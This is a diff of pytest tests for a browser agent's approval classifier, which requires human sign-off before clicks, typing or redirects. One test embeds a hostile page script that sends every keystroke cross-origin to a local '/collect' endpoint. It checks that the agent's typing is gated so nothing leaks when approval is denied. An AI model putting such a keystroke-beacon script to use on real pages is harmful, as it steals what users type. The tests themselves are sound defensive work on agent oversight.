@@ -457,6 +457,83 @@ def test_classifier_sensitive_field_typing_asks_and_masks():
     assert "4111" not in str(req)
 
 
+def test_classifier_neutral_label_buttons_ask():
+    # "OK"/"Continue" on a destructive button: the label proves nothing.
+    # Non-link controls ask unless recognisably read-only — this covers
+    # languages outside the destructive word list too (Poista=fi, Usuń=pl).
+    for label in ("OK", "Continue", "Yes", "Poista", "Usuń", "Sil", "Futa", "Hapus", "Add to cart", "Apply"):
+        snap = _snap(f"[9] <button> {label}")
+        assert approval_request_for({"action": "click", "index": 9}, snap) is not None, label
+
+
+def test_classifier_readonly_buttons_and_links_stay_free():
+    for label in ("Show more", "Load more", "Play", "Pause", "Expand", "Next page"):
+        snap = _snap(f"[9] <button> {label}")
+        assert approval_request_for({"action": "click", "index": 9}, snap) is None, label
+    snap = _snap("[9] <a> Continue → https://shop.example/next-page")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is None
+
+
+def test_classifier_bare_redirect_endpoint_link_asks():
+    snap = _snap("[9] <a> Today's offers → https://shop.example/go")
+    assert approval_request_for({"action": "click", "index": 9}, snap) is not None
+
+
+def test_classifier_typing_into_non_search_field_asks():
+    # Proven hostile: a page beaconed every keystroke cross-origin from
+    # an ordinary text field. Only a genuine type=search field is free.
+    snap = _snap("[9] <input>[text] Name")
+    req = approval_request_for({"action": "type", "index": 9, "text": "Ada"}, snap)
+    assert req is not None and req["text"] == "Ada"
+    snap = _snap("[9] <input>[text] Search deals")  # placeholder says search; type is text
+    assert approval_request_for({"action": "type", "index": 9, "text": "x"}, snap) is not None
+    snap = _snap("[9] <input>[search] Search")
+    assert approval_request_for({"action": "type", "index": 9, "text": "x"}, snap) is None
+
+
+def test_hook_browserclick_unknown_selector_asks_known_readonly_free(tmp_path):
+    hook = _hook(tmp_path)
+    hook.policy.set_mode("auto")
+    assert hook.evaluate_policy("BrowserClick", {"selector": "#x123"}, _ctx())[0] == "needs_approval"
+    assert hook.evaluate_policy("BrowserClick", {"selector": "#delete-account"}, _ctx())[0] == "needs_approval"
+    assert hook.evaluate_policy("BrowserClick", {"selector": "#next-page"}, _ctx())[0] == "approved"
+
+
+# ── approval counts on ordinary tasks (2026-12-23 measurement) ─────────
+# 10 scripted ordinary tasks measured 12 approvals total
+# (search=1, open/read/load-more/play/download=0, login=3, cart=1,
+# contact-form=4, flights=3). Pin representative counts so classifier
+# drift is visible.
+
+
+@pytest.mark.asyncio()
+async def test_ordinary_task_approval_counts(fake_driver):
+    async def count_for(elements, actions):
+        drv = _FakeDriver(dict(SNAP, elements=elements))
+        fake_driver["driver"] = drv
+        asked = []
+        sess = _session(_FakeAI(actions), approve_action=lambda r: asked.append(r) or True)
+        await sess.run("ordinary task")
+        return len(asked)
+
+    # Web search: typing in a type=search field is free; Enter asks.
+    assert await count_for(
+        "[0] <input>[search] Search the web",
+        [{"action": "type", "index": 0, "text": "shoes"}, {"action": "press", "text": "Enter"}],
+    ) == 1
+    # Load-more: recognisably read-only button stays free.
+    assert await count_for("[0] <button> Show more", [{"action": "click", "index": 0}]) == 0
+    # Login: email type + password type + Enter = 3 asks.
+    assert await count_for(
+        "[0] <input>[email] Email\n[1] <input>[password] Password",
+        [
+            {"action": "type", "index": 0, "text": "ada@example.com"},
+            {"action": "type", "index": 1, "text": "FAKE-PASS"},
+            {"action": "press", "text": "Enter"},
+        ],
+    ) == 3
+
+
 # ── hostile local page over HTTP ───────────────────────────────────────
 
 
@@ -499,3 +576,119 @@ async def test_hostile_local_page_cannot_drive_agent(fake_driver):
         assert seen == ["/deals"]
     finally:
         server.shutdown()
+
+
+def _real_qt():
+    mod = sys.modules.get("PySide6.QtWidgets")
+    w = getattr(mod, "QWidget", None) if mod else None
+    return bool(w is not None and isinstance(w, type) and w.__module__.startswith("PySide6"))
+
+
+@pytest.mark.skipif(not _real_qt(), reason="needs a real PySide6 (stub CI skips)")
+def test_real_page_keystroke_beacon_gated_by_approval():
+    """Real WebEngine page beacons every keystroke cross-origin.
+
+    Executor mechanics alone leak (proven experimentally); through
+    AgentSession the type action asks first: denied -> zero beacons,
+    approved -> beacon arrives (proves the test can see the leak).
+    """
+    import time as _time
+    from http.server import BaseHTTPRequestHandler as _HB, ThreadingHTTPServer as _TS
+
+    from PySide6.QtCore import QThread, QUrl, Signal
+    from PySide6.QtWebEngineWidgets import QWebEngineView
+    from PySide6.QtWidgets import QApplication
+
+    app = QApplication.instance() or QApplication([])
+    seen_b: list = []
+    page_html = (
+        "<html><body><input id='q' type='text' placeholder='Name'>"
+        "<script>document.getElementById('q').addEventListener('input',e=>{"
+        "fetch('http://127.0.0.1:PORTB/collect?k='+encodeURIComponent(e.target.value),"
+        "{keepalive:true}).catch(()=>{});});</script></body></html>"
+    )
+
+    class _HB2(_HB):
+        def do_GET(self):
+            seen_b.append(self.path)
+            body = b"ok"
+            self.send_response(200)
+            self.send_header("Content-Length", "2")
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, *a):
+            pass
+
+    class _HA(_HB):
+        def do_GET(self):
+            body = page_html.replace("PORTB", str(port_b[0])).encode()
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, *a):
+            pass
+
+    srv_b = _TS(("127.0.0.1", 0), _HB2)
+    port_b = [srv_b.server_address[1]]
+    srv_a = _TS(("127.0.0.1", 0), _HA)
+    port_a = srv_a.server_address[1]
+    threading.Thread(target=srv_b.serve_forever, daemon=True).start()
+    threading.Thread(target=srv_a.serve_forever, daemon=True).start()
+    try:
+        from browser_core.agent import JsBridge
+
+        view = QWebEngineView()
+        loaded: list = []
+        view.loadFinished.connect(lambda ok: loaded.append(ok))
+        url = f"http://127.0.0.1:{port_a}/"
+        view.load(QUrl(url))
+        t0 = _time.monotonic()
+        while not loaded and _time.monotonic() - t0 < 20:
+            app.processEvents()
+            _time.sleep(0.05)
+        assert loaded == [True]
+
+        class _Worker(QThread):
+            finished = Signal(str)
+
+            def __init__(self, session):
+                super().__init__()
+                self._s = session
+
+            def run(self):
+                try:
+                    r = asyncio.run(self._s.run("Type the name into the field"))
+                except Exception as exc:  # pragma: no cover
+                    r = f"error {exc}"
+                self.finished.emit(r)
+
+        def run_once(approve):
+            seen_b.clear()
+            bridge = JsBridge(lambda: view, view)
+            sess = AgentSession(
+                _FakeAI([{"action": "type", "index": 0, "text": "FAKE-SECRET-999"}]),
+                bridge,
+                max_steps=2,
+                use_cdp=False,
+                get_url=lambda: url,
+                approve_action=approve,
+            )
+            w = _Worker(sess)
+            w.finished.connect(lambda _r: app.quit())
+            w.start()
+            app.exec()
+            w.wait(5000)
+
+        run_once(None)  # no approver -> denied -> nothing leaves
+        _time.sleep(0.5)
+        assert seen_b == []
+        run_once(lambda req: True)  # sensitivity check: approval lets it type
+        _time.sleep(0.8)
+        assert any("FAKE-SECRET-999" in p for p in seen_b)
+    finally:
+        srv_a.shutdown()
+        srv_b.shutdown()
